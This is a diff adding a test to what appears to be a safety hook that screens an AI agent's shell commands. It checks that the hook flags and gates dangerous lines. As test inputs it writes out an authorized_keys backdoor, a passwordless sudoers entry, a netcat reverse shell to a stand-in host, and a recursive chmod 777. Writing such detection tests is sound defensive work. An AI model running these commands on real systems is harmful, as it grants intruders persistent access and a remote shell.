@@ -81,3 +81,17 @@ test('Jev client: request shape, secrets removed, bad answers ignored', async ()
   assert.equal(await ask('x', { q: {} }, { b, fetcher: async () => ({ ok: true, json: async () => ({ answers: { q: { noul: 'yes' } } }) }) }), null);
   assert.equal(await ask('x', { q: {} }, { b, fetcher: async () => { throw new Error('down'); } }), null);
 });
+
+test('commands that open the machine up are caught', async () => {
+  const ids = (line) => shellFindings(line, '/work').map((f) => `${f.level}:${f.id}`);
+  assert.ok(ids("echo 'ssh-ed25519 AAAA x' >> ~/.ssh/authorized_keys").includes('high:persistence'));
+  assert.ok(ids('echo "me ALL=(ALL) NOPASSWD: ALL" | tee -a /etc/sudoers').includes('high:persistence'));
+  assert.ok(ids('mkfifo /tmp/p; cat /tmp/p | /bin/sh -i 2>&1 | nc h.example 9001 > /tmp/p').includes('block:reverse-shell'));
+  assert.deepEqual(ids('grep alias ~/.zshrc; cat a.txt > out.txt'), []);
+  let asked = 0;
+  const run = (command, exposes) => before({ session_id: 'exposes', tool_name: 'Bash', tool_input: { command }, cwd: '/work' }, { on: true, jev: async () => { asked++; return { destructive: 0, leaks: 0, planted: 0, exposes }; } });
+  assert.equal((await run('chmod -R 777 /srv/app', 0.9)).decision, 'ask');
+  assert.equal((await run('chmod +x run.sh', 0.1)).decision, null);
+  asked = 0; await run('echo hi 2>/dev/null', 0); assert.equal(asked, 0);
+  await run('echo hi > notes.txt', 0); assert.equal(asked, 1);
+});
